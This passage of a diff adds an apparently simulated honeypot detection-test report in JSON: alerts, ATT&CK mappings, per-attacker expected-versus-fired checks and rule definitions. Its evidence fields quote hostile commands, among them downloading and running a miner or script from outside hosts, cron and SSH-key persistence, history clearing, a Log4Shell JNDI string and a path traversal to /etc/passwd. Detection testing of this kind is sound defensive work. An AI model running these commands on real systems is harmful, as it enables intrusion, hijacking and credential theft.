+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    104
+   ],
+   "evidence": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd",
+   "t": 12.49
+  },
+  {
+   "rule": "hp_ingress_tool_transfer",
+   "title": "Download tool used inside the shell",
+   "level": "high",
+   "techniques": [
+    "T1105"
+   ],
+   "tactics": [
+    "command-and-control"
+   ],
+   "ts": "2026-12-15T03:03:23.869Z",
+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    104
+   ],
+   "evidence": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd",
+   "t": 12.49
+  },
+  {
+   "rule": "hp_chmod_executable",
+   "title": "File made executable",
+   "level": "medium",
+   "techniques": [
+    "T1222.002"
+   ],
+   "tactics": [
+    "defense-evasion"
+   ],
+   "ts": "2026-12-15T03:03:24.273Z",
+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    105
+   ],
+   "evidence": "chmod +x /tmp/.kswapd",
+   "t": 12.894
+  },
+  {
+   "rule": "hp_cryptominer",
+   "title": "Cryptocurrency miner started",
+   "level": "high",
+   "techniques": [
+    "T1496"
+   ],
+   "tactics": [
+    "impact"
+   ],
+   "ts": "2026-12-15T03:03:24.676Z",
+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    107
+   ],
+   "evidence": "nohup /tmp/.kswapd -o stratum+tcp://pool.example.net:3333 -u wallet1 &",
+   "t": 13.297
+  },
+  {
+   "rule": "hp_default_account_login",
+   "title": "Login with a default account and weak password",
+   "level": "high",
+   "techniques": [
+    "T1078.001"
+   ],
+   "tactics": [
+    "initial-access",
+    "persistence"
+   ],
+   "ts": "2026-12-15T03:03:28.581Z",
+   "src_ip": "172.30.0.24",
+   "proto": "ssh",
+   "events": [
+    118
+   ],
+   "evidence": "ssh login pi:raspberry",
+   "t": 17.202
+  },
+  {
+   "rule": "hp_ssh_authorized_keys",
+   "title": "SSH key added to authorized_keys",
+   "level": "high",
+   "techniques": [
+    "T1098.004"
+   ],
+   "tactics": [
+    "persistence"
+   ],
+   "ts": "2026-12-15T03:03:29.077Z",
+   "src_ip": "172.30.0.24",
+   "proto": "ssh",
+   "events": [
+    120
+   ],
+   "evidence": "echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCexampleonlynotarealkey simulated\" >> ~/.ssh/authorized_keys",
+   "t": 17.698
+  },
+  {
+   "rule": "hp_cron_persistence",
+   "title": "Cron job written",
+   "level": "high",
+   "techniques": [
+    "T1053.003"
+   ],
+   "tactics": [
+    "persistence",
+    "execution"
+   ],
+   "ts": "2026-12-15T03:03:29.486Z",
+   "src_ip": "172.30.0.24",
+   "proto": "ssh",
+   "events": [
+    121
+   ],
+   "evidence": "(crontab -l 2>/dev/null; echo \"*/5 * * * * /tmp/.x\") | crontab -",
+   "t": 18.107
+  },
+  {
+   "rule": "hp_history_cleared",
+   "title": "Shell history cleared",
+   "level": "high",
+   "techniques": [
+    "T1070.003"
+   ],
+   "tactics": [
+    "defense-evasion"
+   ],
+   "ts": "2026-12-15T03:03:29.891Z",
+   "src_ip": "172.30.0.24",
+   "proto": "ssh",
+   "events": [
+    122
+   ],
+   "evidence": "unset HISTFILE; history -c",
+   "t": 18.512
+  },
+  {
+   "rule": "hp_default_account_login",
+   "title": "Login with a default account and weak password",
+   "level": "high",
+   "techniques": [
+    "T1078.001"
+   ],
+   "tactics": [
+    "initial-access",
+    "persistence"
+   ],
+   "ts": "2026-12-15T03:03:33.234Z",
+   "src_ip": "172.30.0.25",
+   "proto": "telnet",
+   "events": [
+    132
+   ],
+   "evidence": "telnet login admin:admin",
+   "t": 21.855
+  },
+  {
+   "rule": "hp_busybox_probe",
+   "title": "BusyBox applet probe",
+   "level": "medium",
+   "techniques": [
+    "T1082"
+   ],
+   "tactics": [
+    "discovery"
+   ],
+   "ts": "2026-12-15T03:03:34.838Z",
+   "src_ip": "172.30.0.25",
+   "proto": "telnet",
+   "events": [
+    137
+   ],
+   "evidence": "/bin/busybox HCHILE",
+   "t": 23.459
+  },
+  {
+   "rule": "hp_chmod_executable",
+   "title": "File made executable",
+   "level": "medium",
+   "techniques": [
+    "T1222.002"
+   ],
+   "tactics": [
+    "defense-evasion"
+   ],
+   "ts": "2026-12-15T03:03:35.239Z",
+   "src_ip": "172.30.0.25",
+   "proto": "telnet",
+   "events": [
+    138
+   ],
+   "evidence": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh",
+   "t": 23.86
+  },
+  {
+   "rule": "hp_ingress_tool_transfer",
+   "title": "Download tool used inside the shell",
+   "level": "high",
+   "techniques": [
+    "T1105"
+   ],
+   "tactics": [
+    "command-and-control"
+   ],
+   "ts": "2026-12-15T03:03:35.239Z",
+   "src_ip": "172.30.0.25",
+   "proto": "telnet",
+   "events": [
+    138
+   ],
+   "evidence": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh",
+   "t": 23.86
+  },
+  {
+   "rule": "hp_shell_script_run",
+   "title": "Downloaded shell script run",
+   "level": "high",
+   "techniques": [
+    "T1059.004"
+   ],
+   "tactics": [
+    "execution"
+   ],
+   "ts": "2026-12-15T03:03:35.239Z",
+   "src_ip": "172.30.0.25",
+   "proto": "telnet",
+   "events": [
+    138
+   ],
+   "evidence": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh",
+   "t": 23.86
+  },
+  {
+   "rule": "hp_secrets_file_probe",
+   "title": "Request for a secrets file",
+   "level": "medium",
+   "techniques": [
+    "T1552.001"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "ts": "2026-12-15T03:03:36.725Z",
+   "src_ip": "172.30.0.26",
+   "proto": "http",
+   "events": [
+    146
+   ],
+   "evidence": "GET /.env  UA: Mozilla/5.0 zgrab/0.x",
+   "t": 25.346
+  },
+  {
+   "rule": "hp_secrets_file_probe",
+   "title": "Request for a secrets file",
+   "level": "medium",
+   "techniques": [
+    "T1552.001"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "ts": "2026-12-15T03:03:37.632Z",
+   "src_ip": "172.30.0.26",
+   "proto": "http",
+   "events": [
+    149
+   ],
+   "evidence": "GET /.git/config  UA: Mozilla/5.0 zgrab/0.x",
+   "t": 26.253
+  },
+  {
+   "rule": "hp_web_vuln_scan",
+   "title": "Web vulnerability scan from one address",
+   "level": "medium",
+   "techniques": [
+    "T1595.002"
+   ],
+   "tactics": [
+    "reconnaissance"
+   ],
+   "ts": "2026-12-15T03:03:37.934Z",
+   "src_ip": "172.30.0.26",
+   "proto": "http",
+   "events": [
+    146,
+    147,
+    148,
+    149,
+    150
+   ],
+   "amount": 5,
+   "first_ts": "2026-12-15T03:03:36.725Z",
+   "evidence": "5 different path values within 60 s",
+   "t": 26.555
+  },
+  {
+   "rule": "hp_log4shell_string",
+   "title": "JNDI lookup string (Log4Shell) in a request",
+   "level": "high",
+   "techniques": [
+    "T1190"
+   ],
+   "tactics": [
+    "initial-access"
+   ],
+   "ts": "2026-12-15T03:03:39.722Z",
+   "src_ip": "172.30.0.27",
+   "proto": "http",
+   "events": [
+    153
+   ],
+   "evidence": "GET /  UA: ${jndi:ldap://203.0.113.9:1389/Exploit}",
+   "t": 28.343
+  },
+  {
+   "rule": "hp_path_traversal",
+   "title": "Path traversal in a web request",
+   "level": "high",
+   "techniques": [
+    "T1190"
+   ],
+   "tactics": [
+    "initial-access"
+   ],
+   "ts": "2026-12-15T03:03:40.032Z",
+   "src_ip": "172.30.0.27",
+   "proto": "http",
+   "events": [
+    154
+   ],
+   "evidence": "GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd  UA: curl/8.5.0",
+   "t": 28.653
+  }
+ ],
+ "places": {
+  "172.30.0.21": {
+   "label": "Frankfurt, Germany",
+   "lat": 50.11,
+   "lon": 8.68,
+   "simulated": true,
+   "attacker": "a1",
+   "name": "SSH password guesser"
+  },
+  "172.30.0.22": {
+   "label": "Sao Paulo, Brazil",
+   "lat": -23.55,
+   "lon": -46.63,
+   "simulated": true,
+   "attacker": "a2",
+   "name": "Credential stuffer"
+  },
+  "172.30.0.28": {
+   "label": "Lima, Peru",
+   "lat": -12.05,
+   "lon": -77.04,
+   "simulated": true,
+   "attacker": "a8",
+   "name": "Slow guesser (under the threshold)"
+  },
+  "172.30.0.23": {
+   "label": "Shanghai, China",
+   "lat": 31.23,
+   "lon": 121.47,
+   "simulated": true,
+   "attacker": "a3",
+   "name": "Miner dropper"
+  },
+  "172.30.0.29": {
+   "label": "Santiago, Chile",
+   "lat": -33.45,
+   "lon": -70.67,
+   "simulated": true,
+   "attacker": "n1",
+   "name": "Ordinary visitor"
+  },
+  "172.30.0.24": {
+   "label": "Amsterdam, Netherlands",
+   "lat": 52.37,
+   "lon": 4.9,
+   "simulated": true,
+   "attacker": "a4",
+   "name": "Persistence kit"
+  },
+  "172.30.0.25": {
+   "label": "Hanoi, Vietnam",
+   "lat": 21.03,
+   "lon": 105.85,
+   "simulated": true,
+   "attacker": "a5",
+   "name": "IoT botnet over Telnet"
+  },
+  "172.30.0.26": {
+   "label": "Ashburn, United States",
+   "lat": 39.04,
+   "lon": -77.49,
+   "simulated": true,
+   "attacker": "a6",
+   "name": "Web vulnerability scanner"
+  },
+  "172.30.0.27": {
+   "label": "Bucharest, Romania",
+   "lat": 44.43,
+   "lon": 26.1,
+   "simulated": true,
+   "attacker": "a7",
+   "name": "Web exploit thrower"
+  }
+ },
+ "attackers": [
+  {
+   "id": "a1",
+   "name": "SSH password guesser",
+   "ip": "172.30.0.21",
+   "expected": [
+    "hp_ssh_bruteforce"
+   ],
+   "fired": {
+    "hp_ssh_bruteforce": 2
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a2",
+   "name": "Credential stuffer",
+   "ip": "172.30.0.22",
+   "expected": [
+    "hp_credential_stuffing"
+   ],
+   "fired": {
+    "hp_credential_stuffing": 1
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a3",
+   "name": "Miner dropper",
+   "ip": "172.30.0.23",
+   "expected": [
+    "hp_chmod_executable",
+    "hp_cryptominer",
+    "hp_default_account_login",
+    "hp_discovery_commands",
+    "hp_ingress_tool_transfer"
+   ],
+   "fired": {
+    "hp_chmod_executable": 1,
+    "hp_cryptominer": 2,
+    "hp_default_account_login": 1,
+    "hp_discovery_commands": 2,
+    "hp_ingress_tool_transfer": 1
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a4",
+   "name": "Persistence kit",
+   "ip": "172.30.0.24",
+   "expected": [
+    "hp_cron_persistence",
+    "hp_default_account_login",
+    "hp_history_cleared",
+    "hp_ssh_authorized_keys"
+   ],
+   "fired": {
+    "hp_cron_persistence": 1,
+    "hp_default_account_login": 1,
+    "hp_history_cleared": 1,
+    "hp_ssh_authorized_keys": 1
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a5",
+   "name": "IoT botnet over Telnet",
+   "ip": "172.30.0.25",
+   "expected": [
+    "hp_busybox_probe",
+    "hp_chmod_executable",
+    "hp_default_account_login",
+    "hp_ingress_tool_transfer",
+    "hp_shell_script_run"
+   ],
+   "fired": {
+    "hp_busybox_probe": 1,
+    "hp_chmod_executable": 1,
+    "hp_default_account_login": 1,
+    "hp_ingress_tool_transfer": 1,
+    "hp_shell_script_run": 1
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a6",
+   "name": "Web vulnerability scanner",
+   "ip": "172.30.0.26",
+   "expected": [
+    "hp_secrets_file_probe",
+    "hp_web_vuln_scan"
+   ],
+   "fired": {
+    "hp_secrets_file_probe": 2,
+    "hp_web_vuln_scan": 1
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a7",
+   "name": "Web exploit thrower",
+   "ip": "172.30.0.27",
+   "expected": [
+    "hp_log4shell_string",
+    "hp_path_traversal"
+   ],
+   "fired": {
+    "hp_log4shell_string": 1,
+    "hp_path_traversal": 1
+   },
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "a8",
+   "name": "Slow guesser (under the threshold)",
+   "ip": "172.30.0.28",
+   "expected": [],
+   "fired": {},
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  },
+  {
+   "id": "n1",
+   "name": "Ordinary visitor",
+   "ip": "172.30.0.29",
+   "expected": [],
+   "fired": {},
+   "missing": [],
+   "unexpected": [],
+   "ok": true
+  }
+ ],
+ "rules": [
+  {
+   "name": "hp_busybox_probe",
+   "title": "BusyBox applet probe",
+   "level": "medium",
+   "techniques": [
+    "T1082"
+   ],
+   "tactics": [
+    "discovery"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_chmod_executable",
+   "title": "File made executable",
+   "level": "medium",
+   "techniques": [
+    "T1222.002"
+   ],
+   "tactics": [
+    "defense-evasion"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_credential_stuffing",
+   "title": "SSH logins with many different usernames from one address",
+   "level": "high",
+   "techniques": [
+    "T1110.004"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "correlation": true,
+   "alerts": true
+  },
+  {
+   "name": "hp_cron_persistence",
+   "title": "Cron job written",
+   "level": "high",
+   "techniques": [
+    "T1053.003"
+   ],
+   "tactics": [
+    "persistence",
+    "execution"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_cryptominer",
+   "title": "Cryptocurrency miner started",
+   "level": "high",
+   "techniques": [
+    "T1496"
+   ],
+   "tactics": [
+    "impact"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_default_account_login",
+   "title": "Login with a default account and weak password",
+   "level": "high",
+   "techniques": [
+    "T1078.001"
+   ],
+   "tactics": [
+    "initial-access",
+    "persistence"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_discovery_commands",
+   "title": "System information discovery after login",
+   "level": "medium",
+   "techniques": [
+    "T1082"
+   ],
+   "tactics": [
+    "discovery"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_history_cleared",
+   "title": "Shell history cleared",
+   "level": "high",
+   "techniques": [
+    "T1070.003"
+   ],
+   "tactics": [
+    "defense-evasion"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_http_probe_path",
+   "title": "Request for a path that only scanners ask for",
+   "level": "informational",
+   "techniques": [],
+   "tactics": [],
+   "correlation": false,
+   "alerts": false
+  },
+  {
+   "name": "hp_ingress_tool_transfer",
+   "title": "Download tool used inside the shell",
+   "level": "high",
+   "techniques": [
+    "T1105"
+   ],
+   "tactics": [
+    "command-and-control"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_log4shell_string",
+   "title": "JNDI lookup string (Log4Shell) in a request",
+   "level": "high",
+   "techniques": [
+    "T1190"
+   ],
+   "tactics": [
+    "initial-access"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_path_traversal",
+   "title": "Path traversal in a web request",
+   "level": "high",
+   "techniques": [
+    "T1190"
+   ],
+   "tactics": [
+    "initial-access"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_secrets_file_probe",
+   "title": "Request for a secrets file",
+   "level": "medium",
+   "techniques": [
+    "T1552.001"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_shell_script_run",
+   "title": "Downloaded shell script run",
+   "level": "high",
+   "techniques": [
+    "T1059.004"
+   ],
+   "tactics": [
+    "execution"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_ssh_authorized_keys",
+   "title": "SSH key added to authorized_keys",
+   "level": "high",
+   "techniques": [
+    "T1098.004"
+   ],
+   "tactics": [
+    "persistence"
+   ],
+   "correlation": false,
+   "alerts": true
+  },
+  {
+   "name": "hp_ssh_bruteforce",
+   "title": "SSH password guessing from one address",
+   "level": "high",
+   "techniques": [
+    "T1110.001"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "correlation": true,
+   "alerts": true
+  },
+  {
+   "name": "hp_ssh_failed_login",
+   "title": "SSH login refused by the honeypot",
+   "level": "informational",
+   "techniques": [],
+   "tactics": [],
+   "correlation": false,
+   "alerts": false
+  },
+  {
+   "name": "hp_web_vuln_scan",
+   "title": "Web vulnerability scan from one address",
+   "level": "medium",
+   "techniques": [
+    "T1595.002"
+   ],
+   "tactics": [
+    "reconnaissance"
+   ],
+   "correlation": true,
+   "alerts": true
+  }
+ ],
+ "techniques": [
+  {
+   "id": "T1053.003",
+   "name": "Scheduled Task/Job: Cron",
+   "url": "https://attack.mitre.org/techniques/T1053/003/"
+  },
+  {
+   "id": "T1059.004",
+   "name": "Command and Scripting Interpreter: Unix Shell",
+   "url": "https://attack.mitre.org/techniques/T1059/004/"
+  },
+  {
+   "id": "T1070.003",
+   "name": "Indicator Removal: Clear Command History",
+   "url": "https://attack.mitre.org/techniques/T1070/003/"
+  },
+  {
+   "id": "T1078.001",
+   "name": "Valid Accounts: Default Accounts",
+   "url": "https://attack.mitre.org/techniques/T1078/001/"
+  },
+  {
+   "id": "T1082",
+   "name": "System Information Discovery",
+   "url": "https://attack.mitre.org/techniques/T1082/"
+  },
+  {
+   "id": "T1098.004",
+   "name": "Account Manipulation: SSH Authorized Keys",
+   "url": "https://attack.mitre.org/techniques/T1098/004/"
+  },
+  {
+   "id": "T1105",
+   "name": "Ingress Tool Transfer",
+   "url": "https://attack.mitre.org/techniques/T1105/"
+  },
+  {
+   "id": "T1110.001",
+   "name": "Brute Force: Password Guessing",
+   "url": "https://attack.mitre.org/techniques/T1110/001/"
+  },
+  {
+   "id": "T1110.004",
+   "name": "Brute Force: Credential Stuffing",
+   "url": "https://attack.mitre.org/techniques/T1110/004/"
+  },
+  {
+   "id": "T1190",
+   "name": "Exploit Public-Facing Application",
+   "url": "https://attack.mitre.org/techniques/T1190/"
+  },
+  {
+   "id": "T1222.002",
+   "name": "File and Directory Permissions Modification: Linux and Mac",
+   "url": "https://attack.mitre.org/techniques/T1222/002/"
+  },
+  {
+   "id": "T1496",
+   "name": "Resource Hijacking",
+   "url": "https://attack.mitre.org/techniques/T1496/"
+  },
+  {
+   "id": "T1552.001",
+   "name": "Unsecured Credentials: Credentials In Files",
+   "url": "https://attack.mitre.org/techniques/T1552/001/"
+  },
+  {
+   "id": "T1595.002",
+   "name": "Active Scanning: Vulnerability Scanning",
+   "url": "https://attack.mitre.org/techniques/T1595/002/"
+  }
+ ]
+}
